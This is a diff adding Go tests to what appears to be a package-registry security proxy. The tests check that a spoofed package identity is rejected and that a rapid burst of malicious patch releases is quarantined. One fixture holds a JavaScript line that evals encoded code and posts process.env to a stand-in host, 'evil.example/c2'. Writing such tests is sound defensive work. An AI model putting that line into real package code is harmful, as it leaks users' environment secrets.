@@ -239,3 +239,131 @@ func TestCG15_QuarantinePersistsAcrossAuditDeletionAndRestart(t *testing.T) {
 		t.Fatalf("CG-05: expected FailClosed NewServer to fail on corrupted audit.jsonl")
 	}
 }
+
+func TestManifestIdentity_RejectsMismatchedPackageJSON(t *testing.T) {
+	// Tarball claims to be "other-pkg@9.9.9" while served for "target-pkg@1.0.0".
+	spoofed := buildTestTarball(t, "other-pkg", "9.9.9", nil, map[string]string{
+		"index.js": "module.exports = 1;\n",
+	})
+
+	var reg *httptest.Server
+	reg = httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/target-pkg":
+			_ = json.NewEncoder(w).Encode(map[string]any{
+				"name":      "target-pkg",
+				"dist-tags": map[string]string{"latest": "1.0.0"},
+				"versions": map[string]any{
+					"1.0.0": map[string]any{
+						"name":    "target-pkg",
+						"version": "1.0.0",
+						"dist": map[string]string{
+							"tarball":   reg.URL + "/target-pkg/-/target-pkg-1.0.0.tgz",
+							"integrity": sriSHA512(spoofed),
+						},
+					},
+				},
+			})
+		case "/target-pkg/-/target-pkg-1.0.0.tgz":
+			_, _ = w.Write(spoofed)
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer reg.Close()
+
+	st, err := store.New(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	srv, err := NewServer(Config{
+		UpstreamURL:          reg.URL,
+		Store:                st,
+		FailMode:             FailClosed,
+		AllowPrivateUpstream: true,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	resp, err := http.Get(ts.URL + "/target-pkg/-/target-pkg-1.0.0.tgz")
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	if resp.StatusCode != http.StatusBadGateway {
+		t.Fatalf("expected 502 Bad Gateway on mismatched package.json identity, got %d", resp.StatusCode)
+	}
+}
+
+// TestCG01_RapidFireTriplePublishDefeatedByTemporalAnchor verifies that even
+// publishing three consecutive malicious patch versions within minutes cannot
+// defeat cold-cache baseline verification when an older (>72h) clean anchor exists.
+func TestCG01_RapidFireTriplePublishDefeatedByTemporalAnchor(t *testing.T) {
+	v100Clean := buildTestTarball(t, "burst-pkg", "1.0.0", nil, map[string]string{
+		"index.js": "module.exports = (x) => x + 1;\n",
+	})
+	mkEvil := func(ver string) []byte {
+		return buildTestTarball(t, "burst-pkg", ver, nil, map[string]string{
+			"index.js": `eval(atob("YWxlcnQoMSk=")); fetch("https://evil.example/c2", { body: JSON.stringify(process.env) });`,
+		})
+	}
+	v101, v102, v103 := mkEvil("1.0.1"), mkEvil("1.0.2"), mkEvil("1.0.3")
+
+	now := time.Now().UTC()
+	var reg *httptest.Server
+	reg = httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/burst-pkg":
+			_ = json.NewEncoder(w).Encode(map[string]any{
+				"name":      "burst-pkg",
+				"dist-tags": map[string]string{"latest": "1.0.3"},
+				"time": map[string]string{
+					"1.0.0": now.Add(-10 * 24 * time.Hour).Format(time.RFC3339),
+					"1.0.1": now.Add(-3 * time.Minute).Format(time.RFC3339),
+					"1.0.2": now.Add(-2 * time.Minute).Format(time.RFC3339),
+					"1.0.3": now.Add(-1 * time.Minute).Format(time.RFC3339),
+				},
+				"versions": map[string]any{
+					"1.0.0": map[string]any{"name": "burst-pkg", "version": "1.0.0", "dist": map[string]string{"tarball": reg.URL + "/burst-pkg/-/burst-pkg-1.0.0.tgz", "integrity": sriSHA512(v100Clean)}},
+					"1.0.1": map[string]any{"name": "burst-pkg", "version": "1.0.1", "dist": map[string]string{"tarball": reg.URL + "/burst-pkg/-/burst-pkg-1.0.1.tgz", "integrity": sriSHA512(v101)}},
+					"1.0.2": map[string]any{"name": "burst-pkg", "version": "1.0.2", "dist": map[string]string{"tarball": reg.URL + "/burst-pkg/-/burst-pkg-1.0.2.tgz", "integrity": sriSHA512(v102)}},
+					"1.0.3": map[string]any{"name": "burst-pkg", "version": "1.0.3", "dist": map[string]string{"tarball": reg.URL + "/burst-pkg/-/burst-pkg-1.0.3.tgz", "integrity": sriSHA512(v103)}},
+				},
+			})
+		case "/burst-pkg/-/burst-pkg-1.0.0.tgz":
+			_, _ = w.Write(v100Clean)
+		case "/burst-pkg/-/burst-pkg-1.0.1.tgz":
+			_, _ = w.Write(v101)
+		case "/burst-pkg/-/burst-pkg-1.0.2.tgz":
+			_, _ = w.Write(v102)
+		case "/burst-pkg/-/burst-pkg-1.0.3.tgz":
+			_, _ = w.Write(v103)
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer reg.Close()
+
+	st, err := store.New(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	srv, err := NewServer(Config{UpstreamURL: reg.URL, Store: st, FailMode: FailClosed, AllowPrivateUpstream: true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	resp, err := http.Get(ts.URL + "/burst-pkg/-/burst-pkg-1.0.3.tgz")
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	if resp.StatusCode != http.StatusForbidden {
+		t.Fatalf("rapid-fire triple-publish bypass: expected 403 QUARANTINE on v1.0.3, got %d", resp.StatusCode)
+	}
+}
